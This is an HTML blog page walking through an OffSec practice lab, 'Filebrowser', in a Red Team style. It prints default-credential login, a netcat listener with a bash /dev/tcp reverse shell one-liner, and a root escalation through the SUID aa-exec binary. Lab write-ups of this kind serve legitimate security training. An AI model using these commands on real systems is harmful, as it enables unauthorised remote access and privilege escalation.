@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Offensive security writeup — penetration testing lab walkthrough.">
+    <meta name="keywords" content="penetration testing, pentesting, OSCP, TryHackMe, cybersecurity, ethical hacking">
+    <meta name="author" content="Darkstar">
+    <meta name="robots" content="index, follow">
+    <title>Offsec - Filebrowser - Walktrough — Darkstar</title>
+    <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+
+    <script src="../../../assets/js/theme.js"></script>
+    <link rel="stylesheet" href="../../../assets/css/writeup.css">
+    <link rel="stylesheet" href="../../../assets/css/global.css">
+    <link rel="stylesheet" href="../../../assets/css/index.css">
+    <link rel="stylesheet" href="../../../assets/css/code.css">
+    <link rel="stylesheet" href="../../../assets/css/explain.css">
+
+    <script src="../../../assets/js/nav.js" defer></script>
+    <script src="../../../assets/js/footer.js" defer></script>
+    <script src="../../../assets/js/zoomer.js" defer></script>
+    <script src="../../../assets/js/writeup.js" defer></script>
+</head>
+<body>
+    <!-- Site header is injected by assets/js/nav.js -->
+    <main>
+        <article class="writeup">
+            <div class="lab-header">
+                <h1 class="lab-title">Offsec - Filebrowser - Walktrough</h1>
+
+                <ul class="lab-meta">
+                    <li><strong>Date</strong> 2026-03-27</li>
+                    <li><strong>Platform</strong> Offsec</li>
+                    <li><strong>Difficulty</strong> Medium</li>
+                    <li><strong>Team</strong> <span class="team-badge red">Red Team</span></li>
+                    <li><strong>Link</strong> <a href="https://portal.offsec.com/machine/filebrowser-213910" target="_blank" rel="noopener noreferrer">Open Lab ↗</a></li>
+                    <li><strong>Tags</strong> <span class="tag">RCE</span> <span class="tag">SUID</span></li>
+                </ul>
+            </div>
+
+            <section class="writeup-section">
+                <h2 class="section-title">Reconnaissance</h2>
+
+                <p>Let's start with an nmap scan</p>
+                <div class="command-wrapper output-block">
+    <div class="output-label">sudo nmap -p- 192.168.212.176</div>
+    <pre><code data-copy-content="└─$ sudo nmap -p- 192.168.212.176&#10;[sudo] password for londra:&#10;Starting Nmap 7.98 ( https://nmap.org )&#10;Nmap scan report for 192.168.212.176&#10;Host is up (0.021s latency).&#10;Not shown: 65533 closed tcp ports (reset)&#10;PORT     STATE SERVICE&#10;22/tcp   open  ssh&#10;8080/tcp open  http-proxy&#10;&#10;Nmap done: 1 IP address (1 host up) scanned in 13.43 seconds">└─$ sudo nmap -p- 192.168.212.176
+[sudo] password for londra:
+Starting Nmap 7.98 ( https://nmap.org )
+Nmap scan report for 192.168.212.176
+Host is up (0.021s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+8080/tcp open  http-proxy
+
+Nmap done: 1 IP address (1 host up) scanned in 13.43 seconds</code></pre>
+</div>
+                <p>A service scan would be unnecessary here because visiting the ip on port 8080 in the brower reveals a login page</p>
+                <img src="images/port8080.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Enumeration</h2>
+
+                <p>The first thing I tried was using the user:pass combination of <b>admin:admin</b><br>
+Which let me in by suprise.</p>
+                <img src="images/logedin.png" class="lab-image zoomable" alt="">
+                <p>Upon log in it seemed that I landed in someones home directory. Probably Linux.<br>
+I see a file called <b>local.txt</b> which looks like the flag.</p>
+                <img src="images/localflag.png" class="lab-image zoomable" alt="">
+                <p>I opened the file and it indeed contained the first flag</p>
+                <img src="images/flag1.png" class="lab-image zoomable" alt="">
+                <p>I noticed the following icon at the top of the page: "&lt;&gt;"<br>
+I clicked on it, it revealed a terminal:</p>
+                <img src="images/commandProof.png" class="lab-image zoomable" alt="">
+                <p>"Command now allowed", I went to <b>Settings</b> -&gt; <b>Global Settings</b><br>
+I could define allowed commands there:</p>
+                <img src="images/allowedAdded.png" class="lab-image zoomable" alt="">
+                <p>Adding these commands didn't work for the current user.<br>
+So I headed to <b>Settings</b> -&gt; <b>User Management</b> and created a new user<br>
+Here, I could add allowed commands for that specific user, and so I did:</p>
+                <ul>
+                    <li>Username: Londra</li>
+                    <li>Password: 1234</li>
+                    <li>Scope: .</li>
+                    <li>Administrator: check</li>
+                    <li>Commands: bash id</li>
+                </ul>
+                <p>I then logged in as the new user, before executing the command I first started a netcat listener:</p>
+                <div class="command-wrapper">
+    <pre><code data-copy-content="nc -nvlp 4444">└─$ nc -nvlp 4444</code></pre>
+</div>
+                <p>Then I executed the following command in the web terminal:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="bash -c 'bash -i &gt;&amp; /dev/tcp/IP/4444 0&gt;&amp;1'">bash -c 'bash -i &gt;&amp; /dev/tcp/IP/4444 0&gt;&amp;1'</code></pre>
+</div>
+                <p>This executed successfully and resulted in a reverse shell:</p>
+                <img src="images/revshell.png" class="lab-image zoomable" alt="">
+            </section>
+            <section class="writeup-section">
+                <h2 class="section-title">Exploitation</h2>
+
+                <p>We are logged in as user <b>david</b>, so I had to escalate privileges.<br>
+One of the first things I normally do is searching for <b>SUID</b> binaries<br>
+I did so in this room as well, I executed the following command inside the reverse shell:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="find / -type f -perm -04000 -ls 2&gt;/dev/null">find / -type f -perm -04000 -ls 2&gt;/dev/null</code></pre>
+</div>
+                <p>I found the following:</p>
+                <img src="images/findSUID.png" class="lab-image zoomable" alt="">
+                <details class="command-explanation">
+    <summary>What is aa-exec</summary>
+    <p>aa-exec is a Linux utility used to run a program under a specific AppArmor security profile.
+AppArmor is a kernel security system that restricts what a program is allowed to do (files it can read, commands it can run, network access, etc.). Think of it like a “permission cage” around processes.</p>
+</details>
+                <p>Since it is a root-owned SUID binary, we can execute <b>aa-exec</b> as root.<br>
+I crafted the following command to extract the root flag:</p>
+                <div class="command-wrapper output-block">
+    <pre><code data-copy-content="aa-exec -p unconfined -- /bin/bash -p">aa-exec -p unconfined -- /bin/bash -p</code></pre>
+</div>
+                <p>And with success:</p>
+                <img src="images/whoamiRoot.png" class="lab-image zoomable" alt="">
+                <p>Now let's read the root flag</p>
+                <img src="images/rootflag.png" class="lab-image zoomable" alt="">
+                <p>That's it, we got the root flag.</p>
+                <p>This was a relatively short room, but I enjoyed it.<br>
+I hope you did too, have a nice rest of your day :)</p>
+            </section>
+        </article>
+    </main>
+
+    <footer>
+        Copyleft &copy; <span id="year"></span> &nbsp;·&nbsp; Darkstar
+    </footer>
+</body>
+</html>
